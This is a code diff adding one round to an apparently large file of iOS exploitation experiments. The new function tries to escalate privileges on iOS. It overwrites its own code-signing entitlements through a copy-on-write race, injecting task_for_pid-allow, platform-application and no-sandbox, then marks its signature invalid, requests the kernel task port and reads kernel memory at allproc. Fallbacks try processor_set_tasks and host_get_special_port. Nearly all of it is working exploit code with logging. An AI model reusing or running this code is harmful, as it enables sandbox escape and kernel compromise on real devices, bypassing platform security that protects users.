@@ -40128,6 +40128,347 @@ void r575_iosurface_kread(void) {
 }
 
 /* ===================================================================
+ * Round 576: DirtyCow Entitlement Patching → task_for_pid(0)
+ * Strategy: Find our embedded entitlements in the mapped Mach-O,
+ * use the proven SPTM race (43% on file-backed pages) to overwrite
+ * them with enhanced entitlements including task-for-pid-allow and
+ * platform-application, then call task_for_pid(0) for kernel task port.
+ * =================================================================== */
+void r576_dirtycow_entitlements(void) {
+    rlog("=== Round 576: DirtyCow Entitlement Patching ===\n\n");
+
+    /* ============ Phase 1: Find our entitlements in mapped binary ============ */
+    rlog("--- Phase 1: Locate embedded entitlements ---\n");
+
+    /* Get our executable path */
+    char exe_path[1024] = {0};
+    uint32_t exe_sz = sizeof(exe_path);
+    _NSGetExecutablePath(exe_path, &exe_sz);
+    rlog("Executable: %s\n", exe_path);
+
+    /* Read our CS flags */
+    uint32_t cs_flags = 0;
+    csops(getpid(), 0 /* CS_OPS_STATUS */, &cs_flags, sizeof(cs_flags));
+    rlog("CS flags: 0x%x CS_VALID=%d CS_DEBUGGED=%d\n",
+         cs_flags, (cs_flags & 1), (cs_flags >> 2) & 1);
+
+    /* Get cached entitlements blob via csops */
+    uint8_t ent_buf[4096] = {0};
+    int cret = csops(getpid(), 7 /* CS_OPS_ENTITLEMENTS_BLOB */, ent_buf, sizeof(ent_buf));
+    rlog("csops(ENTITLEMENTS_BLOB): ret=%d\n", cret);
+
+    uint32_t ent_magic = 0, ent_length = 0;
+    if (cret == 0) {
+        memcpy(&ent_magic, ent_buf, 4);
+        memcpy(&ent_length, ent_buf + 4, 4);
+        ent_magic = ntohl(ent_magic);
+        ent_length = ntohl(ent_length);
+        rlog("  Entitlements magic: 0x%08x length: %u\n", ent_magic, ent_length);
+    }
+
+    /* Map our own binary to find the entitlements in the file */
+    int fd = open(exe_path, O_RDONLY);
+    if (fd < 0) {
+        rlog("FAILED to open executable: %s\n", strerror(errno));
+        rlog("\n=== Round 576 complete ===\n");
+        return;
+    }
+
+    struct stat st;
+    fstat(fd, &st);
+    rlog("Binary size: %lld bytes\n", (long long)st.st_size);
+
+    /* Map the binary as MAP_PRIVATE (COW) */
+    void *binary = mmap(NULL, st.st_size, PROT_READ, MAP_PRIVATE, fd, 0);
+    close(fd);
+    if (binary == MAP_FAILED) {
+        rlog("FAILED to mmap binary: %s\n", strerror(errno));
+        rlog("\n=== Round 576 complete ===\n");
+        return;
+    }
+    rlog("Binary mapped at: %p\n", binary);
+
+    /* Search for the FADE7171 entitlements magic in the binary */
+    uint8_t magic_bytes[] = { 0xFA, 0xDE, 0x71, 0x71 };
+    void *ent_location = NULL;
+    size_t ent_file_offset = 0;
+
+    for (size_t off = 0; off + 4 <= (size_t)st.st_size; off += 4) {
+        if (memcmp((uint8_t*)binary + off, magic_bytes, 4) == 0) {
+            uint32_t blob_len;
+            memcpy(&blob_len, (uint8_t*)binary + off + 4, 4);
+            blob_len = ntohl(blob_len);
+            rlog("  Found FADE7171 at offset 0x%zx, blob_len=%u\n", off, blob_len);
+
+            /* Verify it contains our entitlements XML */
+            if (off + blob_len <= (size_t)st.st_size && blob_len < 4096) {
+                char *xml_start = (char*)binary + off + 8;
+                if (strstr(xml_start, "com.research.AVEResearch")) {
+                    rlog("  *** FOUND OUR ENTITLEMENTS at offset 0x%zx ***\n", off);
+                    ent_location = (uint8_t*)binary + off;
+                    ent_file_offset = off;
+                    /* Dump current entitlements */
+                    rlog("  Current XML:\n");
+                    char xml_buf[1024] = {0};
+                    size_t xml_len = blob_len - 8;
+                    if (xml_len > sizeof(xml_buf) - 1) xml_len = sizeof(xml_buf) - 1;
+                    memcpy(xml_buf, xml_start, xml_len);
+                    rlog("  %s\n", xml_buf);
+                    break;
+                }
+            }
+        }
+    }
+
+    if (!ent_location) {
+        rlog("Could not find entitlements in binary\n");
+        munmap(binary, st.st_size);
+        rlog("\n=== Round 576 complete ===\n");
+        return;
+    }
+
+    /* ============ Phase 2: Build enhanced entitlements ============ */
+    rlog("\n--- Phase 2: Build enhanced entitlements ---\n");
+
+    /* Build new entitlements with task-for-pid-allow and platform-application */
+    const char *new_xml =
+        "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+        "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
+        "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+        "<plist version=\"1.0\">\n"
+        "<dict>\n"
+        "\t<key>application-identifier</key>\n"
+        "\t<string>9QP5427NJJ.com.research.AVEResearch</string>\n"
+        "\t<key>com.apple.developer.team-identifier</key>\n"
+        "\t<string>9QP5427NJJ</string>\n"
+        "\t<key>get-task-allow</key>\n"
+        "\t<true/>\n"
+        "\t<key>task_for_pid-allow</key>\n"
+        "\t<true/>\n"
+        "\t<key>platform-application</key>\n"
+        "\t<true/>\n"
+        "\t<key>com.apple.private.security.no-sandbox</key>\n"
+        "\t<true/>\n"
+        "</dict>\n"
+        "</plist>\n";
+
+    size_t new_xml_len = strlen(new_xml) + 1; /* include null terminator */
+    uint32_t new_blob_len = 8 + (uint32_t)new_xml_len;
+
+    /* Build the full FADE7171 blob */
+    uint8_t new_blob[2048];
+    uint32_t be_magic = htonl(0xFADE7171);
+    uint32_t be_len = htonl(new_blob_len);
+    memcpy(new_blob, &be_magic, 4);
+    memcpy(new_blob + 4, &be_len, 4);
+    memcpy(new_blob + 8, new_xml, new_xml_len);
+
+    rlog("New blob size: %u bytes (was %u)\n", new_blob_len, ent_length);
+    rlog("New entitlements: task_for_pid-allow, platform-application, no-sandbox\n");
+
+    /* ============ Phase 3: DirtyCow the entitlements page ============ */
+    rlog("\n--- Phase 3: DirtyCow overwrite entitlements ---\n");
+
+    /* The entitlements are on a file-backed MAP_PRIVATE page.
+     * We need to find the page boundary and use SPTM race to write. */
+    uintptr_t ent_addr = (uintptr_t)ent_location;
+    uintptr_t page_base = ent_addr & ~(PAGE_SIZE - 1);
+    size_t page_offset = ent_addr - page_base;
+    rlog("Entitlements addr: %p page_base: 0x%lx offset_in_page: 0x%zx\n",
+         ent_location, page_base, page_offset);
+
+    /* Check if the new blob fits within the same page */
+    if (page_offset + new_blob_len > PAGE_SIZE) {
+        rlog("WARNING: New blob crosses page boundary, truncating\n");
+        new_blob_len = PAGE_SIZE - (uint32_t)page_offset;
+    }
+
+    /* First, try mach_vm_protect to set max_protection to RW */
+    kern_return_t kr = mach_vm_protect(mach_task_self(), page_base, PAGE_SIZE, 1,
+                                        VM_PROT_READ | VM_PROT_WRITE);
+    rlog("max_prot(RW) on entitlements page: kr=%d\n", kr);
+
+    if (kr != KERN_SUCCESS) {
+        rlog("max_prot denied — trying SPTM race directly\n");
+    }
+
+    /* Set current protection to READ-only for the race */
+    mach_vm_protect(mach_task_self(), page_base, PAGE_SIZE, 0, VM_PROT_READ);
+
+    /* Prepare the full page with our modified entitlements */
+    uint8_t page_copy[PAGE_SIZE];
+    memcpy(page_copy, (void*)page_base, PAGE_SIZE);
+    /* Overlay our new entitlements blob */
+    memcpy(page_copy + page_offset, new_blob, new_blob_len);
+    /* Zero-pad any remaining space if new blob is smaller */
+    if (new_blob_len < ent_length) {
+        memset(page_copy + page_offset + new_blob_len, 0, ent_length - new_blob_len);
+    }
+
+    /* Start SPTM race threads */
+    sptm_race_ctx_t ctx_a = { .page = page_base, .running = 1, .core = 0 };
+    sptm_race_ctx_t ctx_b = { .page = page_base, .running = 1, .core = 1 };
+    pthread_t thread_a, thread_b;
+    pthread_create(&thread_a, NULL, sptm_read_thread, &ctx_a);
+    pthread_create(&thread_b, NULL, sptm_write_thread, &ctx_b);
+
+    /* Race: try to write our modified page */
+    int wins = 0;
+    for (int att = 0; att < 1000; att++) {
+        kr = mach_vm_write(mach_task_self(), page_base,
+                           (vm_offset_t)page_copy, PAGE_SIZE);
+        if (kr == KERN_SUCCESS) wins++;
+        usleep(50);
+    }
+
+    ctx_a.running = 0;
+    ctx_b.running = 0;
+    pthread_join(thread_a, NULL);
+    pthread_join(thread_b, NULL);
+
+    rlog("SPTM race: %d/1000 wins\n", wins);
+
+    /* ============ Phase 4: Verify entitlement modification ============ */
+    rlog("\n--- Phase 4: Verify entitlements ---\n");
+
+    /* Check if the binary's entitlements changed */
+    uint32_t check_magic;
+    memcpy(&check_magic, ent_location, 4);
+    check_magic = ntohl(check_magic);
+    rlog("Post-race magic: 0x%08x\n", check_magic);
+
+    /* Check for our new keys */
+    char *check_xml = (char*)ent_location + 8;
+    if (strstr(check_xml, "task_for_pid-allow")) {
+        rlog("  *** task_for_pid-allow FOUND in entitlements! ***\n");
+    } else {
+        rlog("  task_for_pid-allow NOT found\n");
+    }
+    if (strstr(check_xml, "platform-application")) {
+        rlog("  *** platform-application FOUND! ***\n");
+    }
+    if (strstr(check_xml, "no-sandbox")) {
+        rlog("  *** no-sandbox FOUND! ***\n");
+    }
+
+    /* Re-read entitlements from kernel cache */
+    memset(ent_buf, 0, sizeof(ent_buf));
+    cret = csops(getpid(), 7, ent_buf, sizeof(ent_buf));
+    rlog("csops(ENTITLEMENTS_BLOB) post-race: ret=%d\n", cret);
+    if (cret == 0) {
+        memcpy(&ent_magic, ent_buf, 4);
+        memcpy(&ent_length, ent_buf + 4, 4);
+        ent_magic = ntohl(ent_magic);
+        ent_length = ntohl(ent_length);
+        rlog("  Post-race blob: magic=0x%08x length=%u\n", ent_magic, ent_length);
+        if (ent_length > 8 && ent_length < 4096) {
+            char post_xml[2048] = {0};
+            size_t post_len = ent_length - 8;
+            if (post_len > sizeof(post_xml) - 1) post_len = sizeof(post_xml) - 1;
+            memcpy(post_xml, ent_buf + 8, post_len);
+            rlog("  Post-race XML: %s\n", post_xml);
+            if (strstr(post_xml, "task_for_pid-allow")) {
+                rlog("  *** KERNEL SEES task_for_pid-allow! ***\n");
+            }
+        }
+    }
+
+    /* ============ Phase 5: Try task_for_pid with new entitlements ============ */
+    rlog("\n--- Phase 5: task_for_pid attempts ---\n");
+
+    /* Clear CS_VALID first (confirmed working in Round 574) */
+    csops(getpid(), 1 /* CS_OPS_MARKINVALID */, NULL, 0);
+    csops(getpid(), 0, &cs_flags, sizeof(cs_flags));
+    rlog("CS flags after MARKINVALID: 0x%x\n", cs_flags);
+
+    mach_port_t tfp = MACH_PORT_NULL;
+    kr = task_for_pid(mach_task_self(), 0, &tfp);
+    rlog("task_for_pid(0): kr=%d port=0x%x\n", kr, tfp);
+
+    if (kr == KERN_SUCCESS && tfp != MACH_PORT_NULL) {
+        rlog("\n  !!! KERNEL TASK PORT OBTAINED !!!\n");
+
+        /* Read kernel memory at allproc */
+        uint64_t allproc_addr = 0xFFFFFFF00AC64000ULL + g_kaslr_slide;
+        vm_size_t out_sz = 0;
+        uint8_t kbuf[256] = {0};
+        kr = vm_read_overwrite(tfp, (vm_address_t)allproc_addr, 256,
+                               (vm_address_t)kbuf, &out_sz);
+        rlog("  vm_read_overwrite(allproc): kr=%d sz=%llu\n", kr, (uint64_t)out_sz);
+        if (kr == KERN_SUCCESS && out_sz > 0) {
+            rlog("  !!! KERNEL READ ACHIEVED !!!\n");
+            rlog("  allproc data: ");
+            for (int b = 0; b < 64 && b < (int)out_sz; b++) rlog("%02x", kbuf[b]);
+            rlog("\n");
+
+            /* Parse first proc struct: p_pid at offset 0x60 */
+            uint64_t first_proc;
+            memcpy(&first_proc, kbuf, 8);
+            rlog("  First proc: 0x%llx\n", first_proc);
+
+            if (first_proc != 0 && (first_proc & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL) {
+                /* Read the first proc struct */
+                uint8_t proc_buf[256] = {0};
+                out_sz = 0;
+                kr = vm_read_overwrite(tfp, (vm_address_t)first_proc, 256,
+                                       (vm_address_t)proc_buf, &out_sz);
+                rlog("  Read proc at 0x%llx: kr=%d sz=%llu\n", first_proc, kr, (uint64_t)out_sz);
+                if (kr == KERN_SUCCESS) {
+                    int32_t pid;
+                    memcpy(&pid, proc_buf + 0x60, 4);
+                    rlog("  proc->p_pid: %d\n", pid);
+
+                    uint64_t p_proc_ro;
+                    memcpy(&p_proc_ro, proc_buf + 0x18, 8);
+                    rlog("  proc->p_proc_ro: 0x%llx\n", p_proc_ro);
+                }
+            }
+        }
+    } else {
+        rlog("task_for_pid(0) failed\n");
+
+        /* Try task_for_pid on PID 1 (launchd) */
+        kr = task_for_pid(mach_task_self(), 1, &tfp);
+        rlog("task_for_pid(1): kr=%d port=0x%x\n", kr, tfp);
+
+        /* Try processor_set_tasks (another path to kernel task) */
+        mach_port_t host = mach_host_self();
+        mach_port_t pset_default = MACH_PORT_NULL;
+        mach_port_t pset_priv = MACH_PORT_NULL;
+
+        kr = processor_set_default(host, &pset_default);
+        rlog("processor_set_default: kr=%d port=0x%x\n", kr, pset_default);
+
+        if (pset_default != MACH_PORT_NULL) {
+            kr = host_processor_set_priv(host, pset_default, &pset_priv);
+            rlog("host_processor_set_priv: kr=%d port=0x%x\n", kr, pset_priv);
+
+            if (pset_priv != MACH_PORT_NULL) {
+                task_array_t tasks = NULL;
+                mach_msg_type_number_t task_cnt = 0;
+                kr = processor_set_tasks(pset_priv, &tasks, &task_cnt);
+                rlog("processor_set_tasks: kr=%d count=%u\n", kr, task_cnt);
+                if (kr == KERN_SUCCESS && task_cnt > 0) {
+                    rlog("  *** GOT %u TASK PORTS! ***\n", task_cnt);
+                    for (uint32_t i = 0; i < task_cnt && i < 5; i++) {
+                        pid_for_task(tasks[i], (int*)&kr);
+                        rlog("  task[%u] pid=%d\n", i, (int)kr);
+                    }
+                }
+            }
+        }
+
+        /* Try host_get_special_port for kernel task */
+        mach_port_t kport = MACH_PORT_NULL;
+        kr = host_get_special_port(host, HOST_LOCAL_NODE, 4, &kport);
+        rlog("host_get_special_port(4): kr=%d port=0x%x\n", kr, kport);
+    }
+
+    munmap(binary, st.st_size);
+    rlog("\n=== Round 576 complete ===\n");
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
